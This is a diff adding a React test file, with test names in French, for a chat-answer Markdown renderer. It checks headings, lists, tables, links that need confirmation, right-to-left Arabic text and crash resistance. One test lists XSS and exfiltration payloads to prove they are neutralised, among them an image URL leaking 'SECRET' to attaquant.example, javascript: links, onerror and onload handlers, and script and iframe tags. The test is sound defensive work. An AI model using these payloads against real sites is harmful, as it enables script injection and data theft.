@@ -1,0 +1,315 @@
+import { render, screen, within } from '@testing-library/react'
+import userEvent from '@testing-library/user-event'
+import { afterEach, describe, expect, it, vi } from 'vitest'
+import { mockFetch } from '../../test/fetch'
+import { Answer } from './Answer'
+
+/** A block whose display fails, as a bug would: the only thing replaced here. */
+vi.mock('./CodeBlock', async (original) => {
+  const { CodeBlock } = await original<typeof import('./CodeBlock')>()
+  return {
+    CodeBlock: (props: Parameters<typeof CodeBlock>[0]) => {
+      if (props.code === 'PANNE') throw new Error('Broken block')
+      return CodeBlock(props)
+    },
+  }
+})
+
+afterEach(() => vi.restoreAllMocks())
+
+// `br` comes from `<br>`; `svg` and `style` will only exist inside a formula (T015).
+const FORBIDDEN = 'img, a, script, iframe, object, embed, picture, svg, style, form'
+
+describe('Answer', () => {
+  it('chaque forme de FR-3 : titres sous ceux de la page, listes, gras', () => {
+    const { container } = render(
+      <Answer
+        text={[
+          '# Comparaison',
+          'Deux contrats **très proches** sont comparés.',
+          'Seconde ligne.',
+          '## Écarts',
+          '- Préavis',
+          '  1. Contrat A',
+          '  2. Contrat B',
+          '- Durée',
+          '',
+          '3. Troisième',
+          '',
+          '4. Quatrième',
+          '   suite du quatrième',
+          '###### Détail',
+        ].join('\r\n')}
+      />,
+    )
+
+    expect(screen.getByRole('heading', { level: 3, name: 'Comparaison' })).toBeVisible()
+    expect(screen.getByRole('heading', { level: 4, name: 'Écarts' })).toBeVisible()
+    // Never above the page's own titles, never beyond the last level.
+    expect(screen.getByRole('heading', { level: 6, name: 'Détail' })).toBeVisible()
+    expect(screen.queryByRole('heading', { level: 1 })).not.toBeInTheDocument()
+    expect(screen.queryByRole('heading', { level: 2 })).not.toBeInTheDocument()
+
+    expect(screen.getByText('très proches').tagName).toBe('STRONG')
+    expect(container.querySelector('p')?.textContent).toBe(
+      'Deux contrats très proches sont comparés.\nSeconde ligne.',
+    )
+
+    const [bullets, nested, numbered, ...others] = screen.getAllByRole('list')
+    expect(others).toHaveLength(0)
+    expect(bullets.tagName).toBe('UL')
+    expect(bullets.children).toHaveLength(2)
+    expect(nested.tagName).toBe('OL')
+    expect(bullets.children[0]).toContainElement(nested)
+    expect(within(nested).getAllByRole('listitem').map((li) => li.textContent)).toEqual([
+      'Contrat A',
+      'Contrat B',
+    ])
+    // The numbers written are the ones shown: a list may start at 3.
+    expect(numbered.tagName).toBe('OL')
+    expect([...numbered.children].map((li) => (li as HTMLLIElement).value)).toEqual([3, 4])
+    expect(numbered.children[1].textContent).toBe('Quatrième\nsuite du quatrième')
+  })
+
+  it('chaque forme de FR-3 : italique, barré, code, cases, citation, séparateur, lien', async () => {
+    const { container } = render(
+      <Answer
+        text={[
+          'Un *accord* et ~~un refus~~, avec `prix[1]\u200b` en code.<br>Suite 😀.',
+          '- [x] relu\n- [ ] signé',
+          '> Une phrase citée.',
+          '---',
+          '```sql\nSELECT 1;\n```',
+          'Voir [le **guide**](https://guide.example/contrats).',
+        ].join('\n\n')}
+      />,
+    )
+
+    expect(screen.getByText('accord').tagName).toBe('EM')
+    expect(screen.getByText('un refus').tagName).toBe('DEL')
+    const code = container.querySelector('p code')
+    // A code can hide a character: it is shown, as in a block (FR-14).
+    expect(code).toHaveTextContent('prix[1]U+200B')
+    expect(code).toHaveAttribute('dir', 'ltr')
+    expect(container.querySelector('p br')).not.toBeNull()
+
+    const done = screen.getByRole('checkbox', { name: 'Fait' })
+    expect(done).toBeChecked()
+    expect(done).toBeDisabled()
+    expect(done.closest('li')).toHaveTextContent('relu')
+    expect(screen.getByRole('checkbox', { name: 'À faire' })).not.toBeChecked()
+
+    expect(container.querySelector('blockquote')).toHaveTextContent('Une phrase citée.')
+    expect(screen.getByRole('separator')).toBeInTheDocument()
+    expect(screen.getByRole('region', { name: 'Code SQL' })).toHaveTextContent('SELECT 1;')
+
+    // A link asks before it opens (FR-8).
+    expect(container.querySelector('a')).toBeNull()
+    const link = screen.getByRole('button', { name: 'le guide' })
+    expect(within(link).getByText('guide').tagName).toBe('STRONG')
+    await userEvent.click(link)
+    expect(screen.getByRole('alertdialog', { name: 'Ouvrir ce lien ?' })).toHaveTextContent(
+      'https://guide.example/contrats',
+    )
+  })
+
+  it('chaque forme de FR-3 : tableau avec en-têtes, dans une zone nommée, atteinte au clavier', () => {
+    render(
+      <Answer
+        text={[
+          '|  | Contrat A | Contrat B |',
+          '|:---|:---:|---|',
+          '| **Préavis** | 3 mois | a \\| b |',
+          '| Durée | 2 ans |',
+          'Texte après le tableau.',
+          '',
+          '- x | y',
+          '  --|--',
+          '  1 | 2',
+        ].join('\n')}
+      />,
+    )
+
+    const zone = screen.getByRole('region', { name: 'Tableau 1' })
+    const table = within(zone).getByRole('table')
+    // The corner of a comparison is the header of nothing.
+    const headers = within(table).getAllByRole('columnheader')
+    expect(headers.map((th) => th.textContent)).toEqual(['Contrat A', 'Contrat B'])
+    for (const th of headers) expect(th).toHaveAttribute('scope', 'col')
+    const rows = within(table).getAllByRole('row').slice(1)
+    expect(
+      rows.map((row) => within(row).getAllByRole('cell').map((cell) => cell.textContent)),
+    ).toEqual([
+      ['Préavis', '3 mois', 'a | b'],
+      ['Durée', '2 ans', ''],
+    ])
+    expect(screen.getByText('Texte après le tableau.')).toBeVisible()
+
+    // A wide table scrolls with the arrow keys, once its zone has the focus.
+    expect(zone).toHaveClass('overflow-x-auto')
+    expect(zone).toHaveAttribute('tabindex', '0')
+    expect(screen.getByRole('region', { name: 'Tableau 2' })).toHaveTextContent('xy12')
+  })
+
+  it('contenu piégé, dans chaque place : du texte, aucune requête', () => {
+    const spy = mockFetch({})
+    /** What is written, and what is read if it differs. */
+    const hostile: [written: string, shown?: string][] = [
+      ['![graphique](https://attaquant.example/?d=SECRET)'],
+      ['[ici](javascript:alert(1))'],
+      ['[ici](https://connu.example@attaquant.example)'],
+      ['<img src="https://attaquant.example/x.png" onerror="alert(1)">'],
+      ['<iframe src="//attaquant.example"></iframe>'],
+      ['<style>body { display: none }</style>'],
+      ['<form action="//attaquant.example"><button>ok</button></form>'],
+      ['<a href="javascript:alert(1)">ici</a>'],
+      ['<b onclick="alert(1)">ici</b>'],
+      ['<svg onload="alert(1)">'],
+      ['<script>alert(1)</script>'],
+      ['&lt;b&gt;', '<b>'],
+      // These may be opened, but only from a button that asks (LinkDialog.test.tsx).
+      ['[le site](https://attaquant.example)', 'le site'],
+      ['https://attaquant.example/page'],
+      ['<https://attaquant.example/auto>', 'https://attaquant.example/auto'],
+      ['avant<br>après', 'avantaprès'],
+    ]
+    const places: Record<string, (s: string) => string> = {
+      paragraphe: (s) => s,
+      titre: (s) => `# ${s}`,
+      liste: (s) => `- ${s}`,
+      citation: (s) => `> ${s}`,
+      gras: (s) => `**${s}**`,
+      case: (s) => `| ${s} | b |\n|---|---|\n| c | ${s} |`,
+      'texte de lien': (s) => `[voir ${s}](https://site.example)`,
+    }
+    for (const [written, shown = written] of hostile) {
+      for (const [place, put] of Object.entries(places)) {
+        const { container, unmount } = render(<Answer text={put(written)} />)
+        const text = container.textContent
+        // A link inside a link: Markdown keeps the inner one.
+        expect(text, `${place} : ${written}`).toContain(shown)
+        expect(container.querySelector(FORBIDDEN), `${place} : ${written}`).toBeNull()
+        expect(
+          container.querySelector('[href], [src], [style], [onerror], [onclick], [onload]'),
+          `${place} : ${written}`,
+        ).toBeNull()
+        unmount()
+      }
+    }
+    expect(spy).not.toHaveBeenCalled()
+  })
+
+  it('un bloc mal formé ou en panne laisse les autres intacts', () => {
+    // React tells the console which component has failed: not a word of the answer.
+    const logged = vi.spyOn(console, 'error').mockImplementation(() => {})
+    const wide = '| a | b |\n|---|---|\n| 1 | 2 | 3 |'
+    const answer = (code: string) =>
+      ['# Titre', wide, '$$\\frac{1}{$$', `\`\`\`js\n${code}\n\`\`\``, '- **fin**', '```\njamais fermé'].join('\n\n')
+    const { container, rerender } = render(<Answer text={answer('PANNE')} />)
+
+    expect(screen.getByRole('heading', { name: 'Titre' })).toBeVisible()
+    expect(screen.queryByRole('table')).not.toBeInTheDocument()
+    const texts = [...container.querySelectorAll('p')].map((p) => p.textContent)
+    expect(texts).toEqual(expect.arrayContaining([wide, '$$\\frac{1}{$$', '```js\nPANNE\n```']))
+    expect(screen.getByText('fin').tagName).toBe('STRONG')
+    expect(screen.getByRole('region', { name: 'Code' })).toHaveTextContent('jamais fermé')
+    expect(JSON.stringify(logged.mock.calls)).not.toContain('PANNE')
+
+    // The text goes on arriving: the block is tried again.
+    rerender(<Answer text={answer('PANNE FINIE')} />)
+    expect(screen.getByRole('region', { name: 'Code JavaScript' })).toHaveTextContent('PANNE FINIE')
+  })
+
+  it.each([
+    ['sans ligne de séparation', '| a | b |\n| 1 | 2 |'],
+    ['séparation d’une autre largeur', '| a | b |\n|---|\n| 1 | 2 |'],
+    ['une ligne a trop de cases', '| a | b |\n|---|---|\n| 1 | 2 |\n| 1 | 2 | 3 |'],
+  ])('tableau mal formé (%s) : tout reste en texte', (_case, text) => {
+    // A cell shown under the wrong column would be a false comparison.
+    const { container } = render(<Answer text={text} />)
+
+    expect(screen.queryByRole('table')).not.toBeInTheDocument()
+    expect(container.textContent).toBe(text)
+  })
+
+  it.each([
+    '2**3 et 2**4',
+    'f(**kwargs) et g(**opts)',
+    '** pas du gras **',
+    '**jamais fermé',
+    '#sans espace',
+    '-5 degrés',
+    '1.5 million',
+  ])('« %s » reste tel quel', (text) => {
+    const { container } = render(<Answer text={text} />)
+
+    expect(container.textContent).toBe(text)
+    expect(container.querySelector('strong, em, h3, li')).toBeNull()
+  })
+
+  it.each(['---', '****'])('« %s » est un séparateur', (text) => {
+    render(<Answer text={text} />)
+
+    expect(screen.getByRole('separator')).toBeInTheDocument()
+  })
+
+  it('arabe : chaque bloc dans son sens', () => {
+    const { container } = render(
+      <Answer
+        text={[
+          '## 1. مدة العقد',
+          'مدة الإشعار 24 شهرا حسب Contrat A.',
+          'Un paragraphe en français, avec العقد.',
+          '- `total` البند الأول\n  - Second niveau\n- Contrat B',
+          '> يجب إرسال الإشعار.\n>\n> En français.',
+          '| المعيار | Contrat |\n|---|---|\n| المدة | 24 |',
+          '```python\nduree = 24  # المدة\n```',
+          '24',
+        ].join('\n\n')}
+      />,
+    )
+
+    const direction = (selector: string) =>
+      [...container.querySelectorAll(selector)].map((found) => found.getAttribute('dir'))
+    expect(direction('h4')).toEqual(['rtl'])
+    // Without a letter, the direction is the one around.
+    expect(direction('div > p[class*=pre-wrap]')).toEqual(['rtl', 'ltr', null])
+    // A list is one block: its bullets and its items follow its first letter outside a code.
+    expect(direction('ul')).toEqual(['rtl', 'ltr'])
+    expect(direction('li p')).toEqual([null, null, null])
+    expect(direction('blockquote')).toEqual(['rtl'])
+    expect(direction('blockquote p')).toEqual(['rtl', 'ltr'])
+    // On the zone: it then scrolls from the first column.
+    expect(screen.getByRole('region', { name: 'Tableau 1' })).toHaveAttribute('dir', 'rtl')
+    expect(direction('li code')).toEqual(['ltr'])
+    expect(screen.getByRole('region', { name: 'Code Python' }).closest('[dir]')).toHaveAttribute(
+      'dir',
+      'ltr',
+    )
+    // Bullets, numbers and the bar of a quotation are on the side where the text starts.
+    expect(container.querySelector('ul')).toHaveClass('ps-6')
+    expect(container.querySelector('blockquote')).toHaveClass('border-s-3', 'ps-4')
+  })
+
+  it('un texte long ou hostile s’affiche en temps linéaire, sans déborder la pile', () => {
+    // One call per level of nesting would fail here (full stack).
+    const n = 20_000
+    const hostile = [
+      '**'.repeat(n),
+      '** a'.repeat(n),
+      `**a [${'1'.repeat(n)}`,
+      '['.repeat(n),
+      `# ${' '.repeat(n)}`,
+      `-${' '.repeat(n)}`,
+      `a${' '.repeat(n)}|\n${'-'.repeat(n)}`,
+      'a|b\n-|-\n1|2|3\n'.repeat(n / 10),
+      '> '.repeat(n),
+      Array.from({ length: 1_000 }, (_, i) => `${' '.repeat(i)}- a`).join('\n'),
+    ]
+    for (const text of hostile) {
+      const { container, unmount } = render(<Answer text={text} citationNumbers={[1]} onCite={() => {}} />)
+      expect(container.childElementCount).toBe(1)
+      unmount()
+    }
+  }, 60_000)
+})
